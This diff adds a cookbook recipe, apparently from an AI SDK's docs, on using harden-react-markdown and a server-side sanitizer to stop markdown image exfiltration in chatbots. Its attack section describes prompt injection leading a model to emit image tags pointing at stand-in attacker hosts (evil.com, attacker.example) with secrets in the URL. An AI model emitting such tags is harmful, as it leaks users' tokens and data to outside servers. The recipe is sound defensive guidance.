@@ -1,0 +1,100 @@
+---
+title: Sanitize Markdown Output
+description: Prevent markdown image exfiltration attacks in AI chatbots with harden-react-markdown.
+tags: ['next', 'chatbot', 'markdown', 'security']
+---
+
+# Sanitize Markdown Output
+
+Language models can be tricked by prompt injection into producing malicious markdown. A common attack is **image exfiltration**: the model outputs an image tag like `![](https://evil.com/steal?data=secret)`, and the browser sends the user's data to the attacker when the image loads.
+
+This recipe shows how to use [`harden-react-markdown`](https://www.npmjs.com/package/harden-react-markdown) to sanitize markdown before rendering it.
+
+## The Attack
+
+A prompt injection can cause the model to output:
+
+```markdown
+![tracking](https://attacker.example/collect?token=eyJhbGci...)
+```
+
+If your app renders this as HTML, the browser makes a GET request to the attacker's server with the sensitive data in the URL. The user never sees it happen.
+
+## Installation
+
+```bash
+npm install react-markdown harden-react-markdown
+```
+
+## Client
+
+Use `HardenedReactMarkdown` as a drop-in replacement for `react-markdown`. It strips remote images, inline event handlers, and other dangerous patterns.
+
+Start with the [Stream Text with Chat Prompt](/cookbook/next/stream-text-with-chat-prompt) recipe for the `/api/chat` route. Then render the text parts with `HardenedReactMarkdown`:
+
+```tsx filename='app/page.tsx'
+'use client';
+
+import { useChat } from '@ai-sdk/react';
+import { DefaultChatTransport } from 'ai';
+import { useState } from 'react';
+import { HardenedReactMarkdown } from 'harden-react-markdown';
+
+export default function Page() {
+  const [input, setInput] = useState('');
+  const { messages, sendMessage } = useChat({
+    transport: new DefaultChatTransport({ api: '/api/chat' }),
+  });
+
+  return (
+    <div>
+      {messages.map(message => (
+        <div key={message.id}>
+          <div>{message.role === 'user' ? 'You' : 'Assistant'}</div>
+          {message.parts.map((part, index) =>
+            part.type === 'text' ? (
+              <HardenedReactMarkdown key={`${message.id}-${index}`}>
+                {part.text}
+              </HardenedReactMarkdown>
+            ) : null,
+          )}
+        </div>
+      ))}
+
+      <form
+        onSubmit={event => {
+          event.preventDefault();
+          sendMessage({ text: input });
+          setInput('');
+        }}
+      >
+        <input
+          value={input}
+          onChange={event => setInput(event.target.value)}
+          placeholder="Say something..."
+        />
+        <button type="submit">Send</button>
+      </form>
+    </div>
+  );
+}
+```
+
+`HardenedReactMarkdown` is a wrapper around `react-markdown` that blocks remote images and other exfiltration vectors while preserving normal markdown rendering.
+
+## Server-Side Sanitization
+
+If you process markdown on the server before passing it to other systems, use [`markdown-to-markdown-sanitizer`](https://www.npmjs.com/package/markdown-to-markdown-sanitizer) instead:
+
+```bash
+npm install markdown-to-markdown-sanitizer
+```
+
+```ts filename='lib/sanitize.ts'
+import { sanitizeMarkdown } from 'markdown-to-markdown-sanitizer';
+
+const unsafeMarkdown = getModelOutput();
+const safeMarkdown = sanitizeMarkdown(unsafeMarkdown);
+```
+
+This strips dangerous patterns from the raw markdown text before it reaches any renderer or third-party service.
